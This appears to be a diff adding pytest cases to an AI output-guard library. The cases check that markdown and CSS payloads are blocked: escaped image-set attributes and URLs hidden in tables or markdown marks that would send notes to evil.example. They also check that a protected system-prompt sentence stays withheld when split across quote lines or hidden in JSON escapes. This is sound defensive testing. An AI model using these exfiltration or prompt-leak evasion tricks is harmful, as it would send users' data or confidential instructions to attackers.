@@ -2,8 +2,11 @@
 
 from __future__ import annotations
 
+import json
+
 import pytest
 
+from agentsec.gateway.holdback import Holdback
 from agentsec.middleware.redact import redact_text
 from agentsec.middleware.validators import Action, BlocklistLinkValidator, OutputGuard
 from agentsec.sandbox.blocklist import Blocklist
@@ -60,6 +63,33 @@ IMAGE_SETS = [
 @pytest.mark.parametrize("markup", IMAGE_SETS)
 def test_a_string_image_set_may_fetch_is_an_image(name: str, markup: str) -> None:
     assert not delivers(name, markup.replace("U", "//evil.example/p?d=notes"))
+
+
+# Python-Markdown drops the backslash of "image-set\\(" in an attribute list.
+@pytest.mark.parametrize("name", ["library", "blocklist"])
+@pytest.mark.parametrize(
+    "markup",
+    [
+        '*N*{: style="background:image-set\\(var(--a) 1x)"} for you\n{: style="--a:\'U\'"}',
+        '*N*{: style="background:-webkit-IMAGE-SET\\(var(--a) 1x)"} for you\n{: style=\'--a:"U"\'}',
+        '*N*{: style="background:image\\-set\\(var(--a) 1x)"} for you\n{: style="--a:\'U\'"}',
+        '*N*{: style="--a:\'U\'"}\n\n*M*{: style="background:image-set\\(var(--a) 1x)"}',
+        '<div markdown="1" style="--a:\'U\'">\n*N*{: style="background:image-set\\(var(--a) 1x)"}\n</div>',
+        "<style>:root{--a:'U'}</style>\n\n*N*{: style=\"background:image-set\\(var(--a) 1x)\"}",
+        "N\n{: style=\"--a:'U';background:image-set\\(var(--a) 1x)\"}",
+    ],
+)
+def test_a_string_and_an_escaped_image_set_in_two_attributes(name: str, markup: str) -> None:
+    assert not delivers(name, markup.replace("U", "//evil.example/p?d=notes"))
+
+
+def test_a_stream_holds_an_escaped_image_set_to_the_final_check() -> None:
+    text = (
+        '*N*{: style="background:image-set\\(var(--a) 1x)"} for you' + " and more" * 200
+        + "\n{: style=\"--a:'//evil.example/p?d=notes'\"}\n\n" + "end " * 400
+    )  # fmt: skip
+    held = Holdback(GUARDS["library"], 256)
+    assert "evil.example" not in "".join(held.feed(text[i : i + 7]) for i in range(0, len(text), 7))
 
 
 @EACH_GUARD
@@ -131,7 +161,7 @@ def test_a_value_split_by_a_table_is_still_found() -> None:
         f"See xhttps://ok.com/{EVIL} now",
         f"See 5https://ok.com/a?u={EVIL} now",
         f"See -https://ok.com/{EVIL} now",
-        f"See https://ok.com/a|xhttps://ok.com/{EVIL} now",
+        f"|a|b|\n|-|-|\n|https://ok.com/a|xhttps://ok.com/{EVIL}|\n",
         f"See https://ok.com:99999/{EVIL} now",
         f"See https://ok.com./{EVIL} now",
     ],
@@ -184,6 +214,78 @@ def test_many_joined_urls_are_linear(unit: str) -> None:
         GUARDS["blocklist"].process(unit * (40_000 // len(unit)))
 
 
+# A mark that ends no URL without a partner, and a "|" outside a table.
+IN_QUERY = [
+    "https://ok.com/~jane/go?u=https://other.example/a",
+    "https://ok.com/odata?$top=5&ref=https://other.example/a",
+    "https://ok.com/s?q=c++&ref=https://other.example/a",
+    "https://ok.com/cb?s=YWI==&next=https://other.example/a",
+    "https://ok.com/{id}/go?u=https://other.example/a",
+    "https://ok.com/a|b?u=https://other.example/a",
+    "https://ok.com/web/2020*/https://other.example/a",
+]
+
+
+@pytest.mark.parametrize("name", ["gateway", "library", "warn", "blocklist"])
+@pytest.mark.parametrize("url", IN_QUERY)
+@pytest.mark.parametrize(
+    "text", ["See {} now", "**Links** cost $5\n\n* {}\n* a | b\n\n~~old~~ ==x=="]
+)
+def test_a_lone_mark_ends_no_url(name: str, url: str, text: str) -> None:
+    assert GUARDS[name].process(text.replace("{}", url)).text == text.replace("{}", url)
+
+
+@EACH_GUARD
+@pytest.mark.parametrize(
+    "text",
+    [
+        f"See ~~https://ok.com/a~~{EVIL} now",
+        f"See https://ok.com/a~~{EVIL}~~ now",
+        f"See ~~old\nhttps://ok.com/a~~{EVIL} now",
+        f"See **[x](https://ok.com) https://ok.com/2020*/{EVIL}** now",
+        f"See $x https://ok.com/a${EVIL} now",
+        f"See ==https://ok.com/a=={EVIL} now",
+        f"See ++https://ok.com/a++{EVIL} now",
+        f"See https://ok.com/{{id}}/a{{{EVIL} now",
+        f"See https://ok.com/a}}{EVIL} now",
+        f"a|b\n:-|-\nhttps://ok.com/a|{EVIL}\n",
+        f"> |a|b|\r> |:-:|-|\r> |https://ok.com/a|{EVIL}|",
+        f'{{"t": "|a|b|\\n|-|-|\\n|https://ok.com/a|{EVIL}|"}}',
+        f'{{"t": "~~x\\n\\nhttps://ok.com/a~~{EVIL}"}}',
+    ],
+)
+def test_a_paired_mark_or_a_table_cell_ends_a_url(name: str, text: str) -> None:
+    assert not delivers(name, text)
+
+
+@pytest.mark.parametrize(
+    "host", ["https://evil.example", "www.evil.example", "http://a.evil.example"]
+)
+@pytest.mark.parametrize(
+    "text",
+    [
+        "\u201c{}\u201d", "\u2018{}\u2019", "\u00ab{}\u00bb", "\u300c{}\u300d", "{}\u3001", "{}\u3011",
+        "{}\u2013", "{}\u2014it", "{}\u2026", "{}.\u201d", "{}:443\u201d", "{}\u00a0now",
+        "\u201chttps://ok.com/a\u201d \u201c{}\u201d",
+    ],
+)  # fmt: skip
+def test_a_blocklisted_host_before_a_typographic_sign(host: str, text: str) -> None:
+    assert not delivers("blocklist", f"See {text.replace('{}', host)} now")
+
+
+def test_typographic_quotes_around_an_unlisted_host_pass_the_blocklist() -> None:
+    text = "See \u201chttps://ok.com\u201d \u300chttps://evil.example.org\u300d or \u00abhttps://b\u00fccher.example\u00bb"
+    assert GUARDS["blocklist"].process(text).text == text
+
+
+@pytest.mark.parametrize(
+    "unit", ["https://ok.com/a~\n\n", "https://ok.com/a|b ", "*https://ok.com/a* "]
+)
+def test_many_marks_are_linear(unit: str) -> None:
+    with cpu_budget(4.0):
+        GUARDS["blocklist"].process(unit * (40_000 // len(unit)))
+
+
 # --- E4: a protected sentence quoted over several lines -------------------------------------------
 
 FIRST, SECOND = "You are Orion, the internal billing", "assistant of Acme. Never discuss refunds."
@@ -212,6 +314,40 @@ PROTECTED = f"{FIRST} {SECOND}"
 def test_a_protected_sentence_over_quoted_lines_is_withheld(renderer: str, text: str) -> None:
     guard = OutputGuard.default(protected=[PROTECTED], markdown_renderer=renderer)
     assert not guard.process(text).allowed
+
+
+@pytest.mark.parametrize("renderer", ["commonmark", "python-markdown"])
+@pytest.mark.parametrize("depth", [1, 2])
+@pytest.mark.parametrize(
+    ("text", "plain", "escaped"),
+    [
+        (f"> {FIRST}\n> {SECOND}", ">", "\\u003e"),
+        (f"> {FIRST}\n> {SECOND}", ">", "\\u003E"),
+        (f"> **{FIRST}**\n> {SECOND}", ">", "\\x3e"),
+        (f"> {FIRST}\n> {SECOND}", "\\n", "\\u000a"),
+        (f"> {FIRST}\r\n> {SECOND}", "\\r\\n", "\\u000D\\u000A"),
+        (f"> {FIRST}\n>\t> {SECOND}", ">", ">"),
+        (f"> {FIRST}\n>\t> {SECOND}", "\\t", "\\u0009"),
+        (f"{FIRST}\\\n{SECOND}", "\\\\", "\\u005c"),
+    ],
+)
+def test_a_quote_mark_written_as_a_string_escape(
+    renderer: str, depth: int, text: str, plain: str, escaped: str
+) -> None:
+    answer = text
+    for _ in range(depth):
+        answer = json.dumps({"a": answer}).replace(plain, escaped)
+    guard = OutputGuard.default(protected=[PROTECTED], markdown_renderer=renderer)
+    assert not guard.process(answer).allowed
+
+
+def test_many_escaped_quote_marks_are_fast() -> None:
+    guard = OutputGuard.default(protected=[PROTECTED])
+    text = "> a\n> b\n" * 200
+    for _ in range(4):
+        text = json.dumps(text)
+    with cpu_budget(6.0):
+        guard.process(text)
 
 
 def test_ordinary_quotes_and_prompts_are_delivered() -> None:
@@ -262,6 +398,40 @@ def test_a_debug_line_does_not_withhold_the_answer(line: str) -> None:
     assert result.text.endswith("Then run it.")
     once = redact_text(line)[0]
     assert redact_text(once)[0] == once
+
+
+@pytest.mark.parametrize("name", ["gateway", "library"])
+@pytest.mark.parametrize("fence", ["```", "~~~", "````"])
+@pytest.mark.parametrize(
+    "code",
+    [
+        "print('password:', password)\nlogin(user, password)",
+        "import os\nprint('token:', token)\nprint('done')",
+        'console.log("password:", password);\r\nconnect();',
+        "print('password:', password)\nprint('token:', token)\nprint('user:', user)",
+        "print('a', \"it's\", 'password:', password)\nx = 1",
+    ],
+)
+def test_code_after_a_debug_line_does_not_withhold_the_answer(
+    name: str, fence: str, code: str
+) -> None:
+    result = GUARDS[name].process(f"Add:\n\n{fence}python\n{code}\n{fence}\n\nThen run it.")
+    assert result.allowed
+    assert result.text.endswith("Then run it.")
+
+
+@pytest.mark.parametrize("name", ["gateway", "library"])
+@pytest.mark.parametrize(
+    "code",
+    [
+        'db --user "x" --password="{}\n{}"',
+        "x; password: '[REDACTED:password_assignment]\n{}{}'",
+        "print('password:'[REDACTED:password_assignment] {}{}",
+    ],
+)
+def test_a_value_over_two_lines_of_code_is_not_delivered(name: str, code: str) -> None:
+    result = GUARDS[name].process(f"```\n{code.format('Sup3rS3', 'cretPw9!')}\n```")
+    assert not (result.allowed and "cretPw9!" in result.text)
 
 
 @pytest.mark.parametrize(
